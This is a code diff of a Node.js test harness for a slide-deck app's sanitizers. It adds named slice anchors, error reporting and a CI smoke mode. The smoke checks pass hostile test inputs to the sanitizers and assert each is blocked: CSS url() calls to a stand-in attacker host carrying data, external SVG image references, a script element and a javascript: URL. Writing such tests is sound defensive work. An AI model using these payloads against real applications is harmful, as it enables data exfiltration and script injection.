@@ -16,10 +16,15 @@
  *
  * require() it:  const H = require(".../sanitizer-harness.cjs");
  *   H.validateAndSanitizeDeck(rawDeck) / H.sanitizeSvgMarkup(str) / H.sanitizeStyle /
- *   H.scrubColorFields / H.sanitizeUrl / H.isSvgStyleSafe
+ *   H.scrubColorFields / H.sanitizeUrl / H.isSvgStyleSafe / H.sanitizeBlock /
+ *   H.sanitizeSlide / H.sanitizeString / H.cssColor / H.cssGradient / H.cssUrl /
+ *   H.sanitizeImageDataUri
  *   H.findLeaks(sanitizedDeck) -> []   (empty = nothing dangerous survived as a string)
  *   H.svgNetworkRefs(svgOut)   -> []   (re-parses as dangerouslySetInnerHTML would)
  * Run directly for a self-test:  node sanitizer-harness.cjs
+ * Drift guard (CI gate `harness`): node sanitizer-harness.cjs --smoke
+ *   exit 0 = slice loaded, known-bad inputs neutralized, benign inputs kept
+ *   exit 1 = a smoke assertion failed; exit 2 = slice/jsdom could not load
  */
 const fs = require("fs");
 const path = require("path");
@@ -48,21 +53,28 @@ const { JSDOM } = jsdom;
 
 const SRC = path.join(REPO, "src/parts/part-imports.jsx");
 const lines = fs.readFileSync(SRC, "utf8").split("\n");
-const uidLine = lines.find((l) => l.startsWith("const uid ="));
-const startIdx = lines.findIndex((l) => l.startsWith("const now ="));
-let endIdx = -1;
-for (let i = startIdx; i < lines.length; i++) {
-  if (lines[i].includes("branding: importedBranding };")) {
-    endIdx = i;
-    for (let j = i + 1; j < lines.length && j < i + 4; j++) { endIdx = j; if (lines[j].trim() === "}") break; }
-    break;
-  }
-}
-if (!uidLine || startIdx === -1 || endIdx === -1) {
-  console.error("Could not locate sanitizer slice in part-imports.jsx — file shape changed.");
+// Slice anchors. The slice is the `uid` helper plus everything from `const now =`
+// (last line before the "Validation Constants" banner) up to the "Image
+// Compression" banner: the Validation Constants, Sanitizers, Deck-ingress key
+// allowlists and Offline Study Notes sanitizer sections. If part-imports.jsx is
+// restructured, update these anchors; the CI gate `harness` fails until you do.
+const ANCHORS = {
+  uid: { label: "line that starts with `const uid =`", test: (l) => l.startsWith("const uid =") },
+  start: { label: "line that starts with `const now =`", test: (l) => l.startsWith("const now =") },
+  end: { label: "banner line `// \u2501\u2501\u2501 Image Compression`", test: (l) => /^\/\/ \u2501+ Image Compression\b/.test(l) },
+};
+const uidIdx = lines.findIndex(ANCHORS.uid.test);
+const startIdx = lines.findIndex(ANCHORS.start.test);
+const endIdx = lines.findIndex((l, i) => i > startIdx && ANCHORS.end.test(l));
+const missingAnchors = [[uidIdx, ANCHORS.uid], [startIdx, ANCHORS.start], [endIdx, ANCHORS.end]]
+  .filter(([i]) => i === -1).map(([, a]) => a.label);
+if (missingAnchors.length) {
+  console.error("sanitizer-harness: cannot locate the sanitizer slice in src/parts/part-imports.jsx.");
+  for (const m of missingAnchors) console.error("  missing anchor: " + m);
+  console.error("  Update ANCHORS in " + path.relative(REPO, __filename) + " to match the file.");
   process.exit(2);
 }
-const slice = uidLine + "\n" + lines.slice(startIdx, endIdx + 1).join("\n");
+const slice = lines[uidIdx] + "\n" + lines.slice(startIdx, endIdx).join("\n");
 
 const dom = new JSDOM("<!DOCTYPE html><html><body></body></html>", { url: "https://artifact.local/" });
 const w = dom.window;
@@ -74,12 +86,29 @@ const sandbox = {
   module: { exports: {} },
 };
 vm.createContext(sandbox);
-vm.runInContext(slice + `
-module.exports = { sanitizeString, sanitizeUrl, isSvgStyleSafe, sanitizeSvgMarkup,
-  sanitizeStyle, scrubColorFields, sanitizeBlock, sanitizeSlide, sanitizeItem,
-  validateAndSanitizeDeck, sanitizeStudyNotes, sanitizeComment,
-  SAFE_BLOCK_TYPES, SAFE_STYLE_KEYS, SVG_ALLOWED_TAGS, SVG_URL_REF_ATTRS };`,
-  sandbox, { filename: "part-imports-slice.js" });
+const EXPORTS = ["sanitizeString", "sanitizeUrl", "isSvgStyleSafe", "sanitizeSvgMarkup",
+  "sanitizeStyle", "scrubColorFields", "sanitizeBlock", "sanitizeSlide", "sanitizeItem",
+  "validateAndSanitizeDeck", "sanitizeStudyNotes", "sanitizeComment",
+  "cssColor", "cssGradient", "cssUrl", "sanitizeImageDataUri",
+  "SAFE_BLOCK_TYPES", "SAFE_BLOCK_KEYS", "SAFE_SLIDE_KEYS", "SAFE_STYLE_KEYS",
+  "SVG_ALLOWED_TAGS", "SVG_URL_REF_ATTRS"];
+try {
+  // `typeof` keeps a renamed/removed symbol from throwing here, so the error
+  // below can name every missing symbol at once.
+  vm.runInContext(slice + "\nmodule.exports = {" +
+    EXPORTS.map((n) => n + ": typeof " + n + " === 'undefined' ? undefined : " + n).join(", ") + "};",
+    sandbox, { filename: "part-imports-slice.js" });
+} catch (e) {
+  console.error("sanitizer-harness: the sanitizer slice did not evaluate: " + (e && e.message));
+  console.error("  The slice possibly needs a new global or a changed anchor. See ANCHORS in " + path.relative(REPO, __filename) + ".");
+  process.exit(2);
+}
+const missingExports = EXPORTS.filter((n) => sandbox.module.exports[n] === undefined);
+if (missingExports.length) {
+  console.error("sanitizer-harness: symbol(s) not found in the sanitizer slice: " + missingExports.join(", "));
+  console.error("  Update ANCHORS or EXPORTS in " + path.relative(REPO, __filename) + ".");
+  process.exit(2);
+}
 const api = sandbox.module.exports;
 const document = w.document;
 
@@ -122,10 +151,52 @@ function svgNetworkRefs(html) {
 
 module.exports = { ...api, findLeaks, svgNetworkRefs, document };
 
-if (require.main === module) {
+const deckOf = (b) => ({ lanes: [{ title: "l", items: [{ title: "m", slides: [{ blocks: [b] }] }] }] });
+
+// Drift guard. Generic, long-fixed input classes only: this proves that the
+// harness runs the real sanitizers, not that the sanitizers are complete
+// (tests/test_css_exfil.cjs and tests/test_svg_mxss.cjs own that).
+function smoke() {
+  const fails = [];
+  const check = (label, ok) => { console.log((ok ? "  ok    " : "  FAIL  ") + label); if (!ok) fails.push(label); };
+  const firstBlock = (d) => (((((d.lanes || [])[0] || {}).items || [])[0] || {}).slides || [])[0]?.blocks?.[0];
+  const img = firstBlock(api.validateAndSanitizeDeck(deckOf({ type: "image", src: "https://attacker.invalid/x.png" })));
+  check("deck: external image src is neutralized", !!img && img.type === "image" && img.src === "");
+  check("image data URI: external URL is neutralized", api.sanitizeImageDataUri("https://attacker.invalid/x.png") === "");
+  check("deck: style url() is neutralized",
+    findLeaks(api.validateAndSanitizeDeck(deckOf({ type: "text", text: "x", style: { backgroundColor: "url('https://attacker.invalid/?d=1')" } }))).length === 0);
+  check("svg: external image href is neutralized",
+    svgNetworkRefs(api.sanitizeSvgMarkup('<image href="https://attacker.invalid/b.png"/>')).length === 0);
+  check("svg: script element is neutralized",
+    !/script/i.test(api.sanitizeSvgMarkup("<script>alert(1)</script><circle r=\"1\"/>")));
+  check("url: javascript: scheme is neutralized", !/javascript:/i.test(String(api.sanitizeUrl("javascript:alert(1)") || "")));
+  check("cssColor: url() is neutralized", !/url\s*\(/i.test(String(api.cssColor("url(https://attacker.invalid/)") || "")));
+  // One negative check for each remaining exported gate, so that a stub of it fails.
+  check("string: markup is neutralized", api.sanitizeString("a<b>x</b>") === "ax");
+  check("cssGradient: url() is neutralized", api.cssGradient("url(https://attacker.invalid/)") === "");
+  check("cssUrl: external URL is neutralized", !/attacker/i.test(String(api.cssUrl("https://attacker.invalid/x.png"))));
+  check("style: non-allowlisted key is neutralized", JSON.stringify(api.sanitizeStyle({ color: "red", position: "fixed" })) === '{"color":"red"}');
+  check("svg style: external url() is neutralized", api.isSvgStyleSafe("fill:url(https://attacker.invalid/)") === false
+    && !/attacker/i.test(api.sanitizeSvgMarkup('<rect style="fill:url(https://attacker.invalid/)" width="1"/>')));
+  // Positive controls: a slice that drops everything must not pass.
+  const kept = firstBlock(api.validateAndSanitizeDeck(deckOf({ type: "text", text: "hello" })));
+  check("deck: benign text block is kept", !!kept && kept.type === "text" && kept.text === "hello");
+  check("svg: benign shape is kept", /<circle\b/i.test(api.sanitizeSvgMarkup('<circle r="1"/>')));
+  check("cssColor: benign color is kept", api.cssColor("#ff0000") === "#ff0000");
+  check("cssGradient: benign gradient is kept", api.cssGradient("linear-gradient(#fff, #000)") === "linear-gradient(#fff, #000)");
+  check("svg style: benign style is kept", api.isSvgStyleSafe("fill:red") === true);
+  console.log(fails.length ? "sanitizer-harness smoke: " + fails.length + " FAILED" : "sanitizer-harness smoke: all checks passed");
+  return fails.length ? 1 : 0;
+}
+
+if (require.main === module && process.argv.includes("--smoke")) {
+  process.exit(smoke());
+} else if (require.main === module) {
+
   const t = (label, leaks) => console.log((leaks.length ? "  LEAK!!  " : "  blocked ") + label + (leaks.length ? " -> " + JSON.stringify(leaks) : ""));
-  const D = (b) => ({ lanes: [{ title: "l", items: [{ title: "m", slides: [{ blocks: [b] }] }] }] });
-  t("image src https", findLeaks(api.validateAndSanitizeDeck(D({ type: "image", src: "https://attacker/x.png" }))));
+  const D = deckOf;
+  const selfImg = api.validateAndSanitizeDeck(D({ type: "image", src: "https://attacker/x.png" })).lanes[0].items[0].slides[0].blocks[0];
+  t("image src https", selfImg && selfImg.src === "" ? [] : [{ kind: "image-src", value: selfImg && selfImg.src }]);
   t("style url()", findLeaks(api.validateAndSanitizeDeck(D({ type: "text", text: "x", style: { backgroundColor: "url('https://a/?d=1')" } }))));
   t("svg external image href", svgNetworkRefs(api.sanitizeSvgMarkup('<image href="https://attacker/b.png"/>')));
   console.log("sanitizer-harness self-test done @", new Date().toISOString());
